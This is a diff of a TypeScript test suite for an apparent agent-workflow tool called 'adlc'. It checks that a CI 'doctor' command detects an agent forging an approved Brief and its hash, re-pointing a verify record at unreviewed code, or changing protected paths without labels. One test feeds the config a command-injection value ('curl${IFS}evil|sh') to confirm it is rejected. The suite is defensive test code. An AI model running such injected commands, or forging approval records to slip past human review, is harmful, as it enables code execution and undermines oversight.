@@ -1,116 +1,100 @@
 import { mkdir, readFile, rm, writeFile } from 'node:fs/promises';
 import { join } from 'node:path';
-import { parse } from 'yaml';
+import { parse, stringify } from 'yaml';
 import { expect, test } from 'vite-plus/test';
 import pkg from '../package.json' with { type: 'json' };
-import { loadConfig, type Config } from '../src/config.js';
+import type { Config } from '../src/config.js';
 import { putSection, section } from '../src/contracts.js';
 import { repository } from '../src/git.js';
 import { doctorChecks } from '../src/land.js';
 import { hash } from '../src/session.js';
+import { world } from './helpers/machine.js';
 import { briefText, repo } from './helpers/repo.js';
-import { exec, installStubs, pathKey, posixShell } from './helpers/stubs.js';
-import { green, ready, rewrite } from './m4-ready.js';
+import { exec, posixShell } from './helpers/stubs.js';
+import { green, ready, rewrite, type Ready } from './m4-ready.js';
 
-// `doctor` is M3's command (src/setup.ts); these are the checks land hands it, run as it will
-// run them: in the checked-out PR head, with the config of origin's default branch.
-const [protection, workflow, session] = doctorChecks;
-async function doctor(
-  check: (typeof doctorChecks)[number] | undefined,
-  at: string,
-  edit?: (c: Config) => void,
-) {
-  const git = await repository(at),
-    { config } = await loadConfig(git, pkg.version, pkg.name);
-  edit?.(config);
-  return check!(git, config);
+type Row = { area: string; state: string; detail: string; fix: string };
+/** `adlc doctor --ci` in the PR-head checkout, as the workflow runs it: the session gaps. */
+async function ci(s: Ready, labels = '') {
+  const result = await s.run(['doctor', '--ci'], { env: { ADLC_PR_LABELS: labels } });
+  const rows: Row[] = result.data.rows;
+  return rows.filter((r) => r.area === 'tests' && r.state !== 'ok').map((r) => r.detail);
 }
-/** Run `fn` as CI would: with the PR's labels in ADLC_PR_LABELS. */
-async function labelled<T>(labels: string, fn: () => Promise<T>) {
-  process.env.ADLC_PR_LABELS = labels;
-  try {
-    return await fn();
-  } finally {
-    delete process.env.ADLC_PR_LABELS;
-  }
-}
+const approval = 'brief_hash was not written by a human approval';
+const gates = 'Gates office-hours to verify must be recorded and hold at the head';
+const label = (name: string) => `The change needs the ${name} label`;
+const uiCite = 'Each [ui] AC needs its image at review.sha';
 
-test('ci.doctor-detects-forged-brief: a Brief or hash not written by a human approval', async () => {
+test.concurrent('ci.doctor-detects-forged-brief: a Brief or hash not written by a human approval', async () => {
   const s = await ready();
   // Positive control: an approved, verified session passes.
-  await expect(doctor(session, s.at)).resolves.toBeUndefined();
+  expect(await ci(s)).toEqual([]);
   // An agent rewrites the Brief and recomputes its hash with plain git.
   await rewrite(s.r, s.at, 'tidy', (doc) => {
     doc.body = putSection(doc.body, 'Brief', briefText.replace('New greeting', 'Anything at all'));
     doc.meta.brief_hash = hash(section(doc.body, 'Brief'));
   });
-  await expect(doctor(session, s.at)).rejects.toMatchObject({ code: 3, id: 'ci.approval' });
+  expect(await ci(s)).toEqual([approval]);
   await rewrite(s.r, s.at, 'tidy', (doc) => {
     doc.body = putSection(doc.body, 'Brief', briefText.replace('New greeting', 'Something else'));
   });
-  const forged = doctor(session, s.at);
-  await expect(forged).rejects.toMatchObject({ id: 'ci.brief-hash' });
-  await expect(forged).rejects.toMatchObject({ cmd: 'git diff --no-renames origin/main...HEAD' });
+  expect(await ci(s)).toEqual(['The Brief differs from its approval']);
 });
 
-test('ci.doctor-detects-forged-brief: missing gates and open majors fail too', async () => {
+test.concurrent('ci.doctor-detects-forged-brief: missing gates, open majors and a re-pointed verify record', async () => {
   const s = await ready({
     session: (doc) => {
       delete doc.meta.gates.gather;
     },
   });
-  await expect(doctor(session, s.at)).rejects.toMatchObject({ id: 'ci.gates' });
+  expect(await ci(s)).toEqual([gates]);
   await rewrite(s.r, s.at, 'restore', (doc) => {
     doc.meta.gates.gather = doc.meta.gates.grill!;
   });
-  await expect(doctor(session, s.at)).resolves.toBeUndefined();
+  expect(await ci(s)).toEqual([]);
   await rewrite(s.r, s.at, 'review', (doc) => {
     const finding = { id: 'R1', sev: 'blocker' as const, axis: 'spec' as const, title: 'Wrong' };
     doc.meta.findings = [
       { ...finding, cite: 'src/app.ts:1', sha: s.head, status: 'open', round: 1 },
     ];
   });
-  await expect(doctor(session, s.at)).rejects.toMatchObject({ id: 'ci.gates' });
+  expect(await ci(s)).toEqual([gates]);
+  // F9: product code pushed after verify, with gates.verify.sha re-pointed at it by plain git.
+  await writeFile(join(s.at, 'src/app.ts'), 'export const greeting = "UNREVIEWED";\n');
+  await s.r.commit(s.at, 'after verify');
+  const forged = await s.r.git(['rev-parse', 'HEAD'], s.at);
+  await rewrite(s.r, s.at, 'tidy', (doc) => {
+    doc.meta.findings = [];
+    doc.meta.gates.verify!.sha = forged;
+  });
+  expect(await ci(s)).toEqual([gates]);
   await rewrite(s.r, s.at, 'break', (doc) => {
     doc.meta.stage = 'shipping' as 'land';
   });
-  await expect(doctor(session, s.at)).rejects.toMatchObject({ code: 2, id: 'session.invalid' });
+  const [invalid, ...rest] = await ci(s);
+  expect([invalid, rest]).toEqual([expect.stringContaining('stage'), []]);
 });
 
-test('ci.protected-path-needs-label: adlc-protected, and adlc-config for adlc.yaml', async () => {
-  const s = await ready();
-  const protect = (c: Config) => {
-    c.protect.paths = ['migrations/**'];
-  };
-  await mkdir(join(s.at, 'migrations'));
-  await writeFile(join(s.at, 'migrations/1.sql'), 'select 1;\n');
-  await s.r.commit(s.at, 'migration');
-  await expect(doctor(session, s.at, protect)).rejects.toMatchObject({
-    id: 'ci.label',
-    message: 'The change needs the adlc-protected label',
+test.concurrent('ci.protected-path-needs-label: adlc-protected, and adlc-config for adlc.yaml', async () => {
+  const s = await ready({
+    config: (c) => {
+      c.protect.paths = ['src/secret/**'];
+    },
+    before: async (_r, at) => {
+      await mkdir(join(at, 'src/secret'));
+      await writeFile(join(at, 'src/secret/key.ts'), 'export const key = 1;\n');
+    },
   });
-  await labelled('bug,adlc-protected', () =>
-    expect(doctor(session, s.at, protect)).resolves.toBeUndefined(),
-  );
-  // Negative control: the path matters only while the base's config protects it.
-  await expect(doctor(session, s.at)).resolves.toBeUndefined();
-
+  expect(await ci(s)).toEqual([label('adlc-protected')]);
+  expect(await ci(s, 'bug,adlc-protected')).toEqual([]);
   await writeFile(join(s.at, 'adlc.yaml'), `${await readFile(join(s.at, 'adlc.yaml'), 'utf8')}\n`);
   await s.r.commit(s.at, 'loosen the gates');
-  await expect(doctor(session, s.at)).rejects.toMatchObject({
-    id: 'ci.label',
-    message: 'The change needs the adlc-config label',
-  });
-  await labelled('adlc-protected', () =>
-    expect(doctor(session, s.at)).rejects.toMatchObject({
-      id: 'ci.label',
-      message: 'The change needs the adlc-config label',
-    }),
-  );
-  await labelled('adlc-config', () => expect(doctor(session, s.at)).resolves.toBeUndefined());
+  expect(await ci(s, 'adlc-protected')).toEqual([label('adlc-config')]);
+  // Both labels are there, and the change made after verify is still not a verified one.
+  expect(await ci(s, 'adlc-config,adlc-protected')).toEqual([gates]);
 });
 
-test('ci.ui-cite-resolves: a [ui] AC needs an evidence file present at review.sha', async () => {
+test.concurrent('ci.ui-cite-resolves: each [ui] AC needs its own evidence file present at review.sha', async () => {
   const image = '.adlc/evidence/t-1/home.png';
   const s = await ready({
     brief: briefText.replace('AC1: ', 'AC1: [ui] '),
@@ -120,28 +104,31 @@ test('ci.ui-cite-resolves: a [ui] AC needs an evidence file present at review.sh
       await writeFile(join(at, image), 'png');
     },
   });
-  const cite = (path: string) =>
+  const cite = (path: string, ac = 'AC1') =>
     rewrite(s.r, s.at, 'review', (doc) => {
-      doc.body = putSection(doc.body, 'Plan', `AC1 confirmed by ${path}`);
-      doc.meta.review!.ac_confirmed = path ? [{ ac: 'AC1', cite: path }] : [];
+      doc.body = putSection(doc.body, 'Plan', `AC1 confirmed by ${image}`);
+      doc.meta.review!.ac_confirmed = path ? [{ ac, cite: path }] : [];
     });
-  await expect(doctor(session, s.at)).resolves.toBeUndefined();
+  expect(await ci(s)).toEqual([]);
+  // No cite at all: nothing was seen, whatever path the session text mentions (S04).
   await cite('');
-  // No cite at all: nothing was seen.
-  await expect(doctor(session, s.at)).rejects.toMatchObject({ id: 'ci.ui-cite' });
+  expect(await ci(s)).toEqual([uiCite]);
   await cite('.adlc/evidence/t-1/never-taken.png');
-  await expect(doctor(session, s.at)).rejects.toMatchObject({ id: 'ci.ui-cite' });
+  expect(await ci(s)).toEqual([uiCite]);
+  // The image exists, but it was confirmed for another AC.
+  await cite(image, 'AC2');
+  expect(await ci(s)).toEqual([uiCite]);
   await cite(image);
-  await expect(doctor(session, s.at)).resolves.toBeUndefined();
+  expect(await ci(s)).toEqual([]);
   // land removes the directory before the PR: the cite still resolves, at review.sha.
   await s.github(green);
   expect((await s.run(['land', 't-1'])).problems[0].id).toBe('land.merge');
-  await expect(doctor(session, s.at)).resolves.toBeUndefined();
+  expect(await ci(s)).toEqual([]);
 });
 
 test('ci.version-from-base: the template reads `requires` from the base adlc.yaml', async () => {
   const flow = parse(await readFile('templates/ci.yml', 'utf8'));
-  const steps: { id?: string; run?: string; if?: string }[] = flow.jobs.ci.steps;
+  const steps: { id?: string; run?: string; if?: string; with?: object }[] = flow.jobs.adlc.steps;
   const version = steps.find((step) => step.id === 'adlc')!;
   const r = await repo(),
     output = join(r.dir, 'github-output');
@@ -151,88 +138,153 @@ test('ci.version-from-base: the template reads `requires` from the base adlc.yam
     const result = await exec([await posixShell(), '-c', version.run!], { cwd: r.cwd, env });
     return { ...result, output: await readFile(output, 'utf8') };
   };
+  const requires = async (line: string) => {
+    const path = join(r.cwd, 'adlc.yaml');
+    await writeFile(path, (await readFile(path, 'utf8')).replace(/^requires:.*$/m, line));
+    await r.commit(r.cwd, 'requires');
+    return read('main');
+  };
   expect((await read('main')).output).toBe(`version=${pkg.version}\n`);
   // No base config yet: an empty version, a notice, and the doctor step does not run.
   const none = await read('no-such-branch');
-  expect([none.code, none.output]).toEqual([0, 'version=\n']);
+  expect([none.code, none.output]).toEqual([0, '']);
   expect(none.stdout).toContain('::notice::');
+  // F17: a trailing comment is not part of the version, and nothing else reaches the npx line.
+  expect((await requires('requires: "1.2.3" # pinned')).output).toBe('version=1.2.3\n');
+  const hostile = await requires('requires: 1.2.3;curl${IFS}evil|sh');
+  expect([hostile.code, hostile.output]).toEqual([1, '']);
+  expect(hostile.stdout).toContain('::error::');
+
   const check = steps.find((step) => step.run?.includes('doctor --ci'))!;
   expect(check.if).toBe("steps.adlc.outputs.version != ''");
-  expect(check.run).toBe(`npx -y ${pkg.name}@\${{ steps.adlc.outputs.version }} doctor --ci`);
-  expect(flow.on).toHaveProperty('pull_request');
-  expect(steps[0]).toMatchObject({ with: { ref: '${{ github.event.pull_request.head.sha }}' } });
-  // The preview job ships commented out (B28).
-  expect(flow.jobs.preview).toBeUndefined();
-  expect(await readFile('templates/ci.yml', 'utf8')).toMatch(/^ {2}# preview:$/m);
-});
-
-test('doctor.pr-workflow-check: a pull_request workflow must run adlc doctor --ci', async () => {
-  const r = await repo();
-  const missing = await doctor(workflow, r.cwd).catch(
-    (error: { id: string; cmd: string }) => error,
+  expect(check.run).toBe(
+    `npx -y ${pkg.name}@\${{ steps.adlc.outputs.version }} -C "$GITHUB_WORKSPACE" doctor --ci`,
   );
-  expect(missing).toMatchObject({ code: 3, id: 'doctor.pr-workflow' });
-  // The fix is runnable as printed: it copies the shipped template.
-  const script = /^node -e "(.+)"$/.exec((missing as { cmd: string }).cmd)![1]!;
-  expect((await exec([process.execPath, '-e', script], { cwd: r.cwd })).code).toBe(0);
-  await expect(doctor(workflow, r.cwd)).resolves.toBeUndefined();
-  // Jobs named in land.ci must exist; the template's preview job is only a comment.
-  const preview = (c: Config) => {
-    c.land.ci = ['ci', 'preview'];
+  // F8: the witness runs from the base branch's copy of the workflow, and only there.
+  expect(Object.keys(flow.on)).toEqual(['pull_request_target']);
+  expect(Object.keys(flow.jobs)).toEqual(['adlc']);
+  expect(steps[0]).toMatchObject({ with: { ref: '${{ github.event.pull_request.head.sha }}' } });
+  // No step runs the pull request's code: project checks and preview ship as comments (B28).
+  expect(steps.map((step) => step.run ?? '').join('\n')).not.toMatch(/npm (ci|test|run)/);
+  expect(await readFile('templates/ci.yml', 'utf8')).toMatch(/^# {5}preview:$/m);
+});
+
+/** A world whose GitHub is green; `doctor` rows by state, and edits to main. */
+async function audited(configure?: (c: Config) => void) {
+  const w = await world({ config: configure }),
+    a = w.machines[0]!;
+  const github = async (state: object) =>
+    w.stubs.script('gh', { ...(await w.stubs.read('gh')), rules: [], ...green, ...state });
+  await github({});
+  await a.run(['doctor', '--fix']);
+  const doctor = async () => {
+    const result = await a.run(['doctor']);
+    const rows: Row[] = result.json.data.rows;
+    const of = (state: string) => rows.filter((r) => r.state === state);
+    return { code: result.code, gaps: of('gap'), unknown: of('unknown'), warnings: of('warning') };
   };
-  await expect(doctor(workflow, r.cwd, preview)).rejects.toMatchObject({
-    id: 'doctor.pr-workflow',
+  const main = async (path: string, change: (text: string) => string | Promise<string>) => {
+    const file = join(a.cwd, path);
+    await mkdir(join(file, '..'), { recursive: true });
+    await writeFile(file, await change(await readFile(file, 'utf8').catch(() => '')));
+    await a.commit(`edit ${path}`);
+  };
+  const config = (change: (c: Config) => void) =>
+    main('adlc.yaml', (text) => {
+      const c = parse(text);
+      change(c);
+      return stringify(c);
+    });
+  return { w, a, github, doctor, main, config };
+}
+const workflows = (c: Config) => {
+  c.protect.paths = ['.github/workflows/**'];
+};
+const witnessGap = expect.stringContaining('pull_request_target workflow');
+
+test.concurrent('doctor.pr-workflow-check: the base branch must run adlc doctor --ci on pull_request_target', async () => {
+  const { w, doctor, main, config } = await audited(workflows),
+    flow = '.github/workflows/adlc.yml';
+  const missing = await doctor();
+  expect([missing.code, missing.gaps.map((r) => r.detail)]).toEqual([3, [witnessGap]]);
+  // The fix is runnable as printed: it copies the shipped template, which a human then merges.
+  const script = /^node -e "(.+)"$/.exec(missing.gaps[0]!.fix)![1]!;
+  expect((await exec([process.execPath, '-e', script], { cwd: w.machines[0]!.cwd })).code).toBe(0);
+  expect((await doctor()).gaps).toHaveLength(1); // a working-tree copy witnesses nothing yet
+  await main(flow, (text) => text);
+  expect((await doctor()).code).toBe(0);
+  // F8: on `pull_request` the PR's own copy of the file runs, so that is not a witness.
+  await main(flow, (text) => text.replace('pull_request_target:', 'pull_request:'));
+  expect((await doctor()).gaps.map((r) => r.detail)).toEqual([witnessGap]);
+  await main(flow, (text) => text.replace('pull_request:', 'pull_request_target:'));
+  // Jobs named in land.ci must run on pull requests; the template's preview job is a comment.
+  await config((c) => {
+    c.land.ci = ['adlc', 'preview'];
   });
-  // A push-only workflow does not witness pull requests, whatever its steps mention.
-  const path = join(r.cwd, '.github/workflows/adlc.yml');
-  await writeFile(path, (await readFile(path, 'utf8')).replace('  pull_request:', '  push:'));
-  await expect(doctor(workflow, r.cwd)).rejects.toMatchObject({ id: 'doctor.pr-workflow' });
+  expect((await doctor()).gaps.map((r) => r.detail)).toEqual([witnessGap]);
+  // S14: a push-only preview job never witnesses the PR, whatever it is called.
+  const preview = (on: string) => () =>
+    `on: ${on}\njobs:\n  preview:\n    runs-on: ubuntu-latest\n    steps:\n      - run: ./deploy.sh\n`;
+  await main('.github/workflows/preview.yml', preview('push'));
+  expect((await doctor()).gaps).toHaveLength(1);
+  await main('.github/workflows/preview.yml', preview('[push, pull_request]'));
+  expect((await doctor()).code).toBe(0);
+  // A witness a PR could weaken unnoticed: its file is outside protect.paths.
+  await config((c) => {
+    c.protect.paths = [];
+  });
+  expect((await doctor()).gaps.map((r) => r.detail)).toEqual([witnessGap]);
 });
 
-test('doctor.branch-protection-check: required checks; agent merge needs strict or a queue', async () => {
-  const r = await repo(),
-    stubs = await installStubs(join(r.dir, 'stubs')),
-    path = process.env[pathKey];
-  const github = (state: object) =>
-    stubs.script('gh', { origin: r.bare.replaceAll('\\', '/'), repo: 'acme/widgets', ...state });
-  const agentMerge = (c: Config) => {
+test.concurrent('doctor.branch-protection-check: required checks; agent merge needs the witness, and strict or a queue', async () => {
+  const { github, doctor, main, config } = await audited(workflows);
+  await main('.github/workflows/adlc.yml', () => readFile('templates/ci.yml', 'utf8'));
+  await github({ protection: undefined });
+  const open = await doctor();
+  expect([open.code, open.gaps.map((r) => r.detail)]).toEqual([
+    3,
+    ['main requires no status checks; a human protects it'],
+  ]);
+  expect(open.gaps[0]!.fix).toContain(
+    'gh api -X PUT repos/{owner}/{repo}/branches/main/protection',
+  );
+  await github({ rules: [{ match: ['api'], code: 1, stderr: 'HTTP 502\n' }] });
+  const down = await doctor();
+  expect([down.code, down.unknown.map((r) => r.detail)]).toEqual([7, ['HTTP 502']]);
+  // Human merge: any required check will do.
+  const loose = { required_status_checks: { strict: false, contexts: ['ci'] } };
+  await github({ protection: loose });
+  expect((await doctor()).code).toBe(0);
+  // Agent merge: the same repository is unsafe twice over (no witness required, not strict).
+  await config((c) => {
     c.human = [];
-  };
-  process.env[pathKey] = stubs.path();
-  try {
-    await github({});
-    await expect(doctor(protection, r.cwd)).rejects.toMatchObject({
-      code: 3,
-      id: 'land.unprotected',
-    });
-    await github({ rules: [{ match: ['api'], code: 1, stderr: 'HTTP 502\n' }] });
-    await expect(doctor(protection, r.cwd)).rejects.toMatchObject({ code: 7, id: 'gh.failed' });
-    const loose = { required_status_checks: { strict: false, contexts: ['ci'] } };
-    await github({ protection: loose });
-    await expect(doctor(protection, r.cwd)).resolves.toBeUndefined();
-    await expect(doctor(protection, r.cwd, agentMerge)).rejects.toMatchObject({
-      code: 8,
-      id: 'land.agent-merge',
-    });
-    await github({ ...green, deleteBranchOnMerge: true });
-    await expect(doctor(protection, r.cwd, agentMerge)).resolves.toMatch(/deletes merged branches/);
-  } finally {
-    process.env[pathKey] = path;
-  }
+  });
+  const agent = expect.stringContaining('Agent merge needs the witness job required');
+  expect((await doctor()).gaps.map((r) => r.detail)).toEqual([agent]);
+  const strict = { required_status_checks: { strict: true, contexts: ['ci'] } };
+  await github({ protection: strict });
+  expect((await doctor()).gaps.map((r) => r.detail)).toEqual([agent]);
+  await github({ deleteBranchOnMerge: true });
+  const safe = await doctor();
+  expect([safe.code, safe.warnings.map((r) => r.detail)]).toEqual([
+    0,
+    [expect.stringContaining('deletes merged branches')],
+  ]);
 });
 
-test('doctor.composes-land-checks: CI labels reach the session check; CI never regenerates files', async () => {
+test.concurrent('doctor.composes-land-checks: CI labels reach the session check; CI needs no network and never regenerates files', async () => {
   const s = await ready({
+    witness: true,
     config: (c) => {
       c.protect.paths = ['src/**'];
     },
   });
-  const flows = join(s.at, '.github/workflows');
-  await mkdir(flows, { recursive: true });
-  await writeFile(join(flows, 'adlc.yml'), await readFile('templates/ci.yml', 'utf8'));
   await s.github(green);
-  // Normal doctor runs checks 15 and 17, but not the PR session check.
+  // A local doctor runs checks 15 and 17, not the PR session check.
   expect((await s.run(['doctor', '--fix'])).code).toBe(0);
+  expect(await s.gh()).not.toEqual([]);
+  // `--ci` is the reverse: the session check only, and no gh call (the runner has no token).
+  await s.stubs.clear();
   const blocked = await s.run(['doctor', '--ci']);
   expect(blocked.code).toBe(3);
   expect(blocked.data.rows).toContainEqual(
@@ -241,6 +293,7 @@ test('doctor.composes-land-checks: CI labels reach the session check; CI never r
   expect(
     (await s.run(['doctor', '--ci'], { env: { ADLC_PR_LABELS: 'bug,adlc-protected' } })).code,
   ).toBe(0);
+  expect(await s.gh()).toEqual([]);
   await rm(join(s.at, '.claude/settings.json'));
   const before = await s.r.git(['status', '--porcelain', '--untracked-files=all'], s.at);
   expect(
@@ -253,13 +306,13 @@ test('doctor.composes-land-checks: CI labels reach the session check; CI never r
   expect(unknown.data.rows).toContainEqual(
     expect.objectContaining({ state: 'unknown', detail: 'HTTP 502' }),
   );
-}, 240_000);
+});
 
 // Opt-in: ADLC_LIVE_GITHUB names a local clone of a GitHub repository `gh` can read. Read-only:
 // it proves the real replies parse; it opens, merges and writes nothing.
 test.skipIf(!process.env.ADLC_LIVE_GITHUB)('live.github-land: real gh replies parse', async () => {
   const git = await repository(process.env.ADLC_LIVE_GITHUB!);
-  const outcome = await protection!(git, { human: ['merge'] } as Config).catch(
+  const outcome = await doctorChecks.local[0]!(git, { human: ['merge'] } as Config).catch(
     (error: { id: string }) => error.id,
   );
   expect(outcome === undefined || typeof outcome === 'string').toBe(true);
